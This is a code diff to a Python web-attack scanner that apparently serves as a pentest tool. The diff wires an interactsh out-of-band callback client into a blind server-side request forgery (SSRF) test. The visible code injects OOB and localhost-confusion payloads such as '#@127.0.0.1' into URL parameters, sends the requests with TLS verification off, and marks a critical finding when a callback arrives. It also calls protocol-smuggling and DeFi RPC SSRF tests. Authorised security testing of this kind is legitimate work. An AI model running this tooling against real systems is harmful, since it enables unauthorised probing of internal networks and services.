@@ -305,27 +305,37 @@ def generate_oob_payloads(oob_domain: str) -> List[str]:
         f"http://{oob_domain}#@127.0.0.1",
     ]
 
-def test_blind_ssrf(base_url: str, params: List[str], oob_domain: str, session: requests.Session):
-    """Send OOB payloads — confirm via your Burp/interactsh listener."""
+def test_blind_ssrf(base_url: str, params: List[str], oob_domain: str,
+                    session: requests.Session, oob=None):
+    """Send OOB payloads; confirm when an interactsh callback arrives."""
     print(f"\033[1;35m[*] Blind SSRF → OOB domain: {oob_domain}\033[0m")
     payloads = generate_oob_payloads(oob_domain)
-    for payload in payloads:
+    for payload in payloads[:3]:
+        token = oob.token("ssrf") if oob is not None else None
+        target = oob.url(token) if oob is not None else payload
         for param in params:
-            test_url = f"{base_url}?{param}={quote(payload)}"
+            test_url = f"{base_url}?{param}={quote(target)}"
             try:
                 session.get(test_url, verify=False, timeout=5)
-                # Can't confirm blind — remind user to check OOB listener
-                print(f"   [>] Sent: {param}={payload[:60]}")
+                print(f"   [>] Sent: {param}={target[:60]}")
             except Exception:
                 pass
-    print(f"\033[0;33m[!] Check your OOB listener at {oob_domain} for DNS/HTTP hits\033[0m")
+        if oob is not None:
+            hit = oob.wait(token, timeout=10)
+            if hit:
+                finding("CRITICAL", "Blind SSRF confirmed via OOB", base_url,
+                        "interactsh callback received",
+                        json.dumps(hit)[:400])
+                return
+    if oob is None:
+        print(f"\033[0;33m[!] Check your OOB listener at {oob_domain} for DNS/HTTP hits\033[0m")
 
 
 # ─────────────────────────────────────────────────────────
 # Main runner
 # ─────────────────────────────────────────────────────────
 
-def run(targets: List[str], oob_domain: str = None):
+def run(targets: List[str], oob_domain: str = None, oob=None):
     session = requests.Session()
     session.headers.update({"User-Agent": "Mozilla/5.0 (Pentest; RedTeam/1.0)"})
 
@@ -342,7 +352,7 @@ def run(targets: List[str], oob_domain: str = None):
         test_protocol_smuggling(target, params, session)
         test_defi_rpc_ssrf(target, params, session)
         if oob_domain:
-            test_blind_ssrf(target, params, oob_domain, session)
+            test_blind_ssrf(target, params, oob_domain, session, oob=oob)
 
     return FINDINGS
 
